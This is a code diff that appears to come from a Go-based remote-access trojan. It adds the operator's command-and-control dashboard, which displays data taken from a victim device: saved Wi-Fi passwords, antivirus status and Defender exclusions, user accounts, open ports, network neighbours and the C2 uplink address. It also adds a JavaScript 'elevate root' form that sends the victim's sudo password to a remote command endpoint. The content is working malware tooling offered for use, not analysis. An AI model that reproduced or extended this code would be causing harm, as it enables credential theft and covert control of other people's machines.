+        <div class="telemetry-item"><div class="telemetry-label">ACTIVE ACCOUNT</div><div class="telemetry-val">%s (HOME: %s)</div></div>
+        <div class="telemetry-item"><div class="telemetry-label">SECURITY PRIVILEGE</div><div class="telemetry-val" style="color:%s; font-weight:bold;">%s</div></div>
+        <div class="telemetry-item"><div class="telemetry-label">PROCESS ID (PID)</div><div class="telemetry-val">PID %d</div></div>
+        <div class="telemetry-item"><div class="telemetry-label">EXECUTABLE BINARY</div><div class="telemetry-val" style="font-size: 0.7rem; opacity: 0.8;">%s</div></div>
+      </div>
+    </div>
+
+    <div class="telemetry-grid" style="margin-top: 20px;">
+      <div class="telemetry-card">
+        <div style="font-size: 0.85rem; color: var(--neon-cyan); font-weight: bold; margin-bottom: 15px; border-bottom: 1px solid rgba(0,242,255,0.3); padding: 0 0 8px 0;">SAVED WI-FI PROFILES & PASSWORDS</div>
+        <div class="telemetry-item">
+          <div class="telemetry-label">EXTRACTED WI-FI CREDENTIALS</div>
+          <pre style="color:var(--neon-green); font-size:0.75rem; white-space:pre-wrap; margin:0; word-break:break-all; background:rgba(0,0,0,0.4); padding:10px; border-radius:6px; border:1px solid rgba(57,255,20,0.2);">%s</pre>
+        </div>
+      </div>
+
+      <div class="telemetry-card">
+        <div style="font-size: 0.85rem; color: var(--neon-cyan); font-weight: bold; margin-bottom: 15px; border-bottom: 1px solid rgba(0,242,255,0.3); padding: 0 0 8px 0;">ENDPOINT SECURITY & DEFENSES</div>
+        <div class="telemetry-item">
+          <div class="telemetry-label">OS SECURITY & ANTIVIRUS STATUS</div>
+          <div class="telemetry-val" style="color:var(--neon-green); font-weight:bold;">%s</div>
+        </div>
+        <div class="telemetry-item" style="margin-top:15px;">
+          <div class="telemetry-label">LOCAL LAN SUBNET & ARP NEIGHBORS</div>
+          <pre style="color:#aaa; font-size:0.7rem; white-space:pre-wrap; margin:0; word-break:break-all; background:rgba(0,0,0,0.4); padding:8px; border-radius:6px;">%s</pre>
+        </div>
+      </div>
+    </div>
+
+    <div class="telemetry-card" style="margin-top: 20px;">
+      <div style="display:flex; justify-content:space-between; align-items:center; margin-bottom: 15px; border-bottom: 1px solid rgba(0,242,255,0.3); padding-bottom: 8px;">
+        <div style="font-size: 0.85rem; color: var(--neon-cyan); font-weight: bold;">ELEVATED SYSTEM INTELLIGENCE & PRIVILEGED ACCOUNTS</div>
+        <button type="button" onclick="elevateRootHardware()" class="btn btn-small" style="border-color: var(--danger) !important; color: var(--danger) !important; background: rgba(255, 49, 49, 0.1) !important; padding:4px 12px !important; font-size:0.65rem !important; border-radius: 6px !important; font-family:'Orbitron', sans-serif !important;">⚡ ELEVATE ROOT (SUDO)</button>
+      </div>
+      <div style="display:grid; grid-template-columns: 1fr 1fr; gap: 15px;">
+        <div class="telemetry-item">
+          <div class="telemetry-label">LOCAL SYSTEM USER ACCOUNTS</div>
+          <div class="telemetry-val" style="color:var(--neon-cyan); font-size:0.75rem;">%s</div>
+        </div>
+        <div class="telemetry-item">
+          <div class="telemetry-label">PRIVILEGED RULES / DEFENDER EXCLUSIONS</div>
+          <div class="telemetry-val" style="color:var(--neon-green); font-size:0.75rem;">%s</div>
+        </div>
+      </div>
+      <div class="telemetry-item" style="margin-top: 10px;">
+        <div class="telemetry-label">ACTIVE SYSTEM LISTENING SOCKETS (OPEN PORTS)</div>
+        <pre style="color:#fff; font-size:0.7rem; white-space:pre-wrap; margin:0; word-break:break-all; background:rgba(0,0,0,0.4); padding:8px; border-radius:6px;">%s</pre>
+      </div>
+      <div class="telemetry-item" style="margin-top: 10px;">
+        <div class="telemetry-label">DEFAULT NETWORK GATEWAY & SYSTEM ROUTES</div>
+        <div class="telemetry-val" style="color:#aaa; font-size:0.75rem;">%s</div>
+      </div>
+    </div>
+
+    <div class="telemetry-card" style="margin-top: 20px;">
+      <div style="font-size: 0.85rem; color: var(--neon-cyan); font-weight: bold; margin-bottom: 15px; border-bottom: 1px solid rgba(0,242,255,0.3); padding: 0 0 8px 0;">NETWORK & HARDWARE INTERFACES</div>
+      <div style="display:grid; grid-template-columns: 1fr 1fr; gap: 15px;">
+        <div class="telemetry-item"><div class="telemetry-label">LOCAL ENDPOINT IP</div><div class="telemetry-val" style="color:var(--neon-cyan); font-weight:bold;">%s</div></div>
+        <div class="telemetry-item"><div class="telemetry-label">HARDWARE MAC ADDRESS(ES)</div><div class="telemetry-val" style="color:var(--neon-green); font-size:0.75rem;">%s</div></div>
+      </div>
+      <div class="telemetry-item" style="margin-top: 5px;"><div class="telemetry-label">ACTIVE NETWORK ADAPTERS</div><div class="telemetry-val" style="font-size:0.75rem;">%s</div></div>
+    </div>
+
+    <div style="margin-top: 20px; padding: 15px; background: rgba(0,0,0,0.6); border-radius: 10px; border: 1px solid rgba(0,242,255,0.25); font-family: 'JetBrains Mono', monospace; font-size: 0.75rem; color: #aaa;">
+      <span style="color:var(--neon-cyan); font-weight:bold;">TARGET C2 UPLINK:</span> %s &nbsp;//&nbsp; <span style="color:var(--neon-green); font-weight:bold;">STATUS: ONLINE (ACTIVE)</span>
+    </div>
+  </div>
+</div>
+
+<div id="sudo-modal-hw" style="display:none; position:fixed; top:0; left:0; width:100vw; height:100vh; background:rgba(0,0,0,0.85); backdrop-filter:blur(10px); z-index:99999; justify-content:center; align-items:center; padding:20px; box-sizing:border-box !important;">
+  <div style="background:#02080d; border:2px solid var(--danger); border-radius:14px; padding:25px; width:90%%; max-width:420px; box-shadow:0 0 30px rgba(255,49,49,0.3); text-align:center; box-sizing:border-box !important;">
+    <div style="color:var(--danger); font-family:'Orbitron', sans-serif !important; font-weight:bold; font-size:1.1rem; margin-bottom:12px;">⚡ ELEVATE TO ROOT (SUDO)</div>
+    <div style="color:#aaa; font-size:0.75rem; font-family:monospace; margin-bottom:20px; line-height:1.4;">Enter target device root / administrator password to unlock elevated system intelligence & privileges:</div>
+    <input type="password" id="sudo-pass-hw" placeholder="enter sudo / root password..." onkeydown="if(event.key==='Enter') submitSudoPassHw()" style="width:100%% !important; max-width:100%% !important; box-sizing:border-box !important; padding:12px; background:#000; border:1px solid rgba(255,49,49,0.5); color:#fff; font-family:monospace; font-size:0.85rem; border-radius:8px; outline:none; text-align:center !important; margin:0 0 20px 0 !important;">
+    <div style="display:flex; gap:10px; justify-content:center;">
+      <button type="button" onclick="submitSudoPassHw()" class="btn btn-small" style="border-color:var(--danger) !important; color:var(--danger) !important; background:rgba(255,49,49,0.15) !important; padding:8px 20px !important; font-size:0.75rem !important; flex:1 !important; font-family:'Orbitron', sans-serif !important;">SUBMIT PASS</button>
+      <button type="button" onclick="closeSudoModalHw()" class="btn btn-small" style="border-color:#555 !important; color:#aaa !important; background:transparent !important; padding:8px 16px !important; font-size:0.75rem !important; flex:1 !important; font-family:'Orbitron', sans-serif !important;">CANCEL</button>
+    </div>
+  </div>
+</div>
+
+<script>
+function elevateRootHardware() {
+  const modal = document.getElementById('sudo-modal-hw');
+  const input = document.getElementById('sudo-pass-hw');
+  if (modal && input) {
+    input.value = '';
+    modal.style.display = 'flex';
+    input.focus();
+  }
+}
+function closeSudoModalHw() {
+  const modal = document.getElementById('sudo-modal-hw');
+  if (modal) modal.style.display = 'none';
+}
+function submitSudoPassHw() {
+  const input = document.getElementById('sudo-pass-hw');
+  if (input && input.value) {
+    const pass = input.value;
+    closeSudoModalHw();
+    let urlStr = 'terminal/exec?cmd=' + encodeURIComponent('set-sudo ' + pass);
+    const storedKey = sessionStorage.getItem('c2_passcode');
+    const currentParams = new URLSearchParams(window.location.search);
+    if (currentParams.has('key')) {
+      urlStr += '&key=' + encodeURIComponent(currentParams.get('key'));
+    } else if (storedKey) {
+      urlStr += '&key=' + encodeURIComponent(storedKey);
+    }
+    if (currentParams.has('deviceId')) urlStr += '&deviceId=' + encodeURIComponent(currentParams.get('deviceId'));
+
+    fetch(urlStr)
+    .then(r => r.text())
+    .then(() => {
+      location.reload();
+    })
+    .catch(err => {
+      alert('Elevation Error: ' + err);
+    });
+  }
+}
+</script>
+</body>
+</html>`, navHeader, deviceID, runtime.GOOS, runtime.GOARCH, telem.OSBuild, hostname, telem.CPUModel, cpuCores, telem.Uptime, telem.TotalRAM, telem.DiskTotal, telem.DiskFree, goVer, username, userHome, privColor, privilegeStr, pid, exePath, wifiData, securityInfo, arpData, privTelem.UserAccounts, privTelem.SecurityExclusions, privTelem.ActiveSockets, privTelem.SystemRoutes, getLocalIP(), telem.MACAddress, telem.NetworkIfaces, c2ServerURL)
+}
